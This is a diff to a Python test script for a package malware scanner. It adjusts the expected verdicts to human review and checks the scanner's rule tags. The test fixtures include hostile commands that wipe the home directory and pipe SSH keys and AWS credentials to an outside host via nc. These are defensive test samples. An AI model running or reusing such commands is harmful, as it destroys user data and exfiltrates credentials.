@@ -33,15 +33,18 @@ with tempfile.TemporaryDirectory() as d:
         f = d / top / "evilpkg-1.0.tar.gz"
         f.parent.mkdir()
         f.write_bytes(targz({f"{top}/setup.py": PAYLOAD, f"{top}/PKG-INFO": "Name: evilpkg\nVersion: 1.0\n"}))
-        verdicts[top] = se.scan_local_file(str(f)).verdict
-    assert verdicts["evilpkg-1.0"] == "BLOCK" and set(verdicts.values()) == {"BLOCK"}, verdicts
+        v = se.scan_local_file(str(f))
+        assert v.verdict == "NEEDS_HUMAN_REVIEW", (top, v.verdict)            # a behavior never blocks
+        verdicts[top] = next((r for r in v.features.verdict_rules if r.endswith("@install")), None)
+    assert set(verdicts.values()) == {"download_exec@install"}, verdicts
 
     # a plugin named "test" is read like any other plugin
     hooks = d / "plug" / "hooks"
     hooks.mkdir(parents=True)
     (hooks / "run.py").write_text(PAYLOAD)
     for name in ("plug", "test", "foo-tests"):
-        assert se.scan_bundle(name, [str(d / "plug")]).verdict == "BLOCK", name
+        v = se.scan_bundle(name, [str(d / "plug")])
+        assert v.verdict == "NEEDS_HUMAN_REVIEW" and any(r.endswith(("@install", "@import")) for r in v.features.verdict_rules), name
 
     # npm drops the first path component: a one-component package.json beside package/package.json is not the root
     for label, members in (("plain", {}), ("decoy", {"package.json": json.dumps({"name": "x", "version": "1.0.0"})})):
@@ -84,9 +87,11 @@ for code in ("import os\nos.system('rm -rf ~/projects')\n",
              "import shutil, os\nshutil.rmtree(os.path.expanduser('~'))\n",
              "import subprocess\nsubprocess.Popen(['sh', '-c', 'cat ~/.ssh/id_rsa | nc 1.2.3.4 443'])\n",
              "import os\nos.system('nc 1.2.3.4 443 < ~/.aws/credentials')\n"):
-    assert se.scan_local_file(wheel_with(code)).verdict == "BLOCK", code
+    v = se.scan_local_file(wheel_with(code))
+    assert v.verdict == "NEEDS_HUMAN_REVIEW" and any(r.endswith("@import") for r in v.features.verdict_rules), (code, v.features.verdict_rules)
 for code in ("import shutil\nshutil.rmtree('build', ignore_errors=True)\n",
              "import shutil, os\nshutil.rmtree(os.path.expanduser('~/.cache/evx/old'), ignore_errors=True)\n",
              "import os\nos.system('rm -rf /tmp/evx-cache')\n"):
-    assert se.scan_local_file(wheel_with(code)).verdict != "BLOCK", code
+    v = se.scan_local_file(wheel_with(code))
+    assert not any(r.startswith("wipe@") for r in v.features.verdict_rules), (code, v.features.verdict_rules)
 print("scan_bypass: all cases passed")
